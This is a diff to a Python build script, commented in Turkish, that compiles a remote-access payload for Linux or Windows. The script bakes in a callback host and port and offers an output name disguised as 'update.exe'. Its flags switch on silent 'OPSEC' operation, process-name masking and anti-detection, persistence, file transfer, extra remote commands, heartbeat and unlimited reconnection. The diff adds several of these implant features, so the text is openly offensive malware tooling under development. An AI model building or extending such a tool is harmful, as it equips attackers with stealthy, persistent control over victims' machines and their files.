@@ -10,6 +10,7 @@ makrolarıyla (-D) enjekte ederek derleme yapar.
 
 Kullanım:
   python3 builder.py --lhost 192.168.1.100 --lport 4444 --os linux
+  python3 builder.py --no-silent --crypto --os linux
   python3 builder.py --help
 """
 
@@ -49,13 +50,14 @@ def parse_arguments():
         epilog="Örnekler:\n"
                "  python3 builder.py --lhost 192.168.1.50 --lport 4444 --os linux\n"
                "  python3 builder.py --lhost 10.0.0.5 --lport 8080 --os windows --output output/update.exe\n"
+               "  python3 builder.py --lhost 127.0.0.1 --lport 5099 --no-silent --crypto\n"
     )
 
     parser.add_argument(
         "--lhost",
         type=str,
         default="127.0.0.1",
-        help="Sunucu dinleme IP adresi (Varsayılan: 127.0.0.1)"
+        help="Sunucu dinleme IP adresi veya domain (Varsayılan: 127.0.0.1)"
     )
 
     parser.add_argument(
@@ -81,11 +83,20 @@ def parse_arguments():
         help="Üretilecek çalıştırılabilir dosya yolu (Varsayılan: output/rric00_payload[_win.exe])"
     )
 
-    parser.add_argument(
+    # Sessiz mod ve debug loglama kontrolü (birbirini dışlayan grup)
+    silent_group = parser.add_mutually_exclusive_group()
+    silent_group.add_argument(
         "--silent",
+        dest="silent",
         action="store_true",
         default=True,
-        help="İstemcide loglama ve konsol çıktılarını tamamen kapat (Sessiz mod / OPSEC)"
+        help="İstemcide loglama ve konsol çıktılarını tamamen kapat (Sessiz mod / OPSEC - Varsayılan)"
+    )
+    silent_group.add_argument(
+        "--no-silent",
+        dest="silent",
+        action="store_false",
+        help="İstemcide konsol çıktılarını ve debug loglarını açık bırak"
     )
 
     parser.add_argument(
@@ -100,6 +111,41 @@ def parse_arguments():
         action="store_true",
         default=False,
         help="Process isim maskeleme ve anti-detection modunu aktif et"
+    )
+
+    parser.add_argument(
+        "--persistence",
+        action="store_true",
+        default=False,
+        help="Kalıcılık (persistence) özelliğini aktif et"
+    )
+
+    parser.add_argument(
+        "--filetransfer",
+        action="store_true",
+        default=False,
+        help="Dosya transferi yeteneğini aktif et"
+    )
+
+    parser.add_argument(
+        "--commands",
+        action="store_true",
+        default=False,
+        help="Gelişmiş komut setini aktif et"
+    )
+
+    parser.add_argument(
+        "--heartbeat",
+        type=int,
+        default=None,
+        help="Heartbeat periyodu (saniye, varsayılan: 30)"
+    )
+
+    parser.add_argument(
+        "--reconnect",
+        type=int,
+        default=None,
+        help="Maksimum yeniden bağlanma deneme sayısı (0 = sınırsız, varsayılan: 0)"
     )
 
     parser.add_argument(
@@ -146,8 +192,9 @@ def build_payload(args) -> bool:
     print(f"[*] Hedef Platform : {args.target_os.upper()}")
     print(f"[*] LHOST           : {args.lhost}")
     print(f"[*] LPORT           : {args.lport}")
-    print(f"[*] Sessiz Mod      : {'Aktif (-DSILENT_MODE)' if args.silent else 'Pasif'}")
+    print(f"[*] Sessiz Mod      : {'Aktif (-DSILENT_MODE)' if args.silent else 'Pasif (Loglar açık)'}")
     print(f"[*] Şifreleme       : {'Aktif' if args.crypto else 'Pasif'}")
+    print(f"[*] Gizlilik        : {'Aktif' if args.stealth else 'Pasif'}")
     print(f"[*] Çıktı Konumu    : {out_path}")
 
     # 3. Derleyici Ön İşlemci Bayraklarını (-D) Hazırla
@@ -156,7 +203,12 @@ def build_payload(args) -> bool:
         lport=args.lport,
         silent=args.silent,
         enable_crypto=args.crypto,
-        enable_stealth=args.stealth
+        enable_stealth=args.stealth,
+        enable_filetransfer=args.filetransfer,
+        enable_persistence=args.persistence,
+        enable_commands=args.commands,
+        heartbeat_interval=args.heartbeat,
+        max_reconnect=args.reconnect,
     )
 
     # 4. Derleme İşlemini Çalıştır
